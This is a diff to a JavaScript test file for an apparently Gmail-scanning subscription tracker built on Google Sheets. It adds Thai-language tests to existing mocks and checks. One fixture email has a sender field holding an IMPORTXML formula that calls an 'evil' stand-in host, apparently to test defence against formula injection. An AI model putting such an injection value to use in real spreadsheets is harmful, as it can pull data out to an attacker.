@@ -7,8 +7,8 @@ const put=(r,c,v)=>{while(grid.length<r)grid.push([]);grid[r-1][c-1]=v};
 const range=(r,c,h=1,w=1)=>{const o={getValues:()=>Array.from({length:h},(_,i)=>Array.from({length:w},(_,j)=>(grid[r+i-1]||[])[c+j-1]??'')),
  setValues:v=>{assert.equal(v.length,h);v.forEach((x,i)=>{assert.equal(x.length,w);x.forEach((y,j)=>put(r+i,c+j,y))});return o},getRow:()=>r,getSheet:()=>sheet};
  for(const k of['setFontWeight','setBackground','setFontColor','setNumberFormat','setDataValidation','setFontSize','setWrap','setVerticalAlignment'])o[k]=()=>o;return o};
-const sheet={getName:()=>'Subscriptions',getRange:range,clearContents:()=>{grid=[]},clear:()=>{grid=[]},setFrozenRows(){},setColumnWidth(){},setHiddenGridlines(){},getMaxRows:()=>1000,hideColumns(){},getLastRow:()=>{let n=grid.length;while(n&&!(grid[n-1]||[]).some(x=>x!==''&&x!=null))n--;return n}};
-let made=false,answer='NO';const ss={getSheetByName:()=>made?sheet:null,insertSheet:()=>{made=true;return sheet},getUrl:()=>'https://sheet',toast(){},setActiveSheet(){}};
+let tabs=new Set();const sheet={getName:()=>[...tabs].find(n=>n==='Subscriptions'||n==='ค่าสมาชิก')||'Subscriptions',getRange:range,clearContents:()=>{grid=[]},clear:()=>{grid=[]},setFrozenRows(){},setColumnWidth(){},setHiddenGridlines(){},getMaxRows:()=>1000,hideColumns(){},getLastRow:()=>{let n=grid.length;while(n&&!(grid[n-1]||[]).some(x=>x!==''&&x!=null))n--;return n}};
+let made=false,answer='NO';const ss={getSheetByName:n=>tabs.has(n)?sheet:null,insertSheet:n=>{made=true;tabs.add(n);return sheet},getUrl:()=>'https://sheet',toast(){},setActiveSheet(){}};
 const dv={requireValueInList:()=>dv,build:()=>0};
 let box=[];const b64=s=>Buffer.from(s).toString('base64url');
 const tb={timeBased:()=>tb,onWeekDay:()=>tb,atHour:()=>tb,create:()=>trig.push({getHandlerFunction:()=>'weeklyReminder'})};
@@ -50,7 +50,7 @@ box=[
  mail(4,'=IMPORTXML("http://evil") <a@evil.com>','Subscription receipt','monthly Total $5.00'),
 ];
 let pass=0;const t=(n,f)=>{try{f();pass++;console.log('ok  ',n)}catch(e){console.log('FAIL',n,'-',e.message.split('\n').slice(0,6).join(' '));process.exitCode=1}};
-ctx.console={log:x=>console.log('LOG',x)};ctx.scan();const cost=lists*5+metas*20+fulls*60;const rows=()=>grid.slice(6).filter(r=>r&&r[0]);const row=re=>rows().find(r=>re.test(r[0]));
+ctx.console={log:x=>console.log('LOG',x)};ctx.scan();const cost=lists*5+metas*20+fulls*60;const EN_ALL=grid[1][1],BOX=box,LIST=ctx.Gmail.Users.Messages.list;const rows=()=>grid.slice(6).filter(r=>r&&r[0]);const row=re=>rows().find(r=>re.test(r[0]));
 for(const r of rows())console.log(r.slice(0,10).map(x=>x instanceof Date?x.toISOString().slice(0,10):x).join(' | '));
 console.log(grid.slice(0,4));
 t('stays inside one minute of Gmail quota (6000 units)',()=>assert(cost<=9000,'units '+cost+' full '+fulls+' of '+metas));
@@ -88,4 +88,11 @@ t('empty mailbox',()=>{box=[];grid=[];ctx.scan();assert.match(alerts.pop(),/No s
 t('Gmail error gives a plain message',()=>{ctx.Gmail.Users.Messages.list=()=>{throw new Error('quota')};ctx.scan();assert.match(alerts.pop(),/did not finish.*Nothing in your Gmail/s)});
 t('a second scan at the same time is refused',()=>{locked=true;const before=JSON.stringify(grid);ctx.scan();locked=false;assert.match(alerts.pop(),/already running/);assert.equal(JSON.stringify(grid),before)});
 t('start page builds',()=>ctx.prepareTemplate());
-console.log(pass+'/31');
+// Thai copy: same mailbox, the sheet has a tab named เริ่มต้น
+ctx.Gmail.Users.Messages.list=LIST;box=BOX;grid=[];tabs=new Set(['เริ่มต้น']);alerts=[];ctx.scan();
+t('thai copy: headers, answers, status and reasons are in Thai',()=>{assert(tabs.has('ค่าสมาชิก'));assert.match(alerts.pop(),/^เสร็จแล้ว เจอค่าสมาชิก \d+ รายการ/);assert.equal(grid[5][0],'บริการ');assert.equal(grid[1][0],'จ่ายรวมต่อปี');
+ const r=row(/Netflix/);assert.equal(r[5],'รายเดือน');assert.equal(r[9],'ใช้งานอยู่');assert.match(r[2],/ราคาขึ้นจาก 349 เป็น 419/);assert.match(String(r[10]),/"วิธียกเลิก"\)$/);assert.match(row(/^จ่ายผ่าน Paddle/)[2],/ไม่รู้ว่าเป็นบริการอะไร/);assert(!rows().some(r=>/[A-Za-z]{4,} [a-z]{3,} [a-z]{3,}/.test(r[2])),'English sentence left in reasons')});
+t('thai copy: answering ไม่ใช้ adds to the savings, same totals as English',()=>{const all=grid[1][1];assert.equal(all,EN_ALL);const i=6+rows().findIndex(r=>/Netflix/.test(r[0]));grid[i][1]='ไม่ใช้';ctx.onEdit({range:{getSheet:()=>sheet,getRow:()=>i+1}});assert.match(grid[2][1],/THB 5,028/)});
+t('thai start page builds',()=>{ctx.prepareTemplateThai();assert.equal(grid[0][0],'หาค่าสมาชิกที่ลืมยกเลิก')});
+
+console.log(pass+'/34');
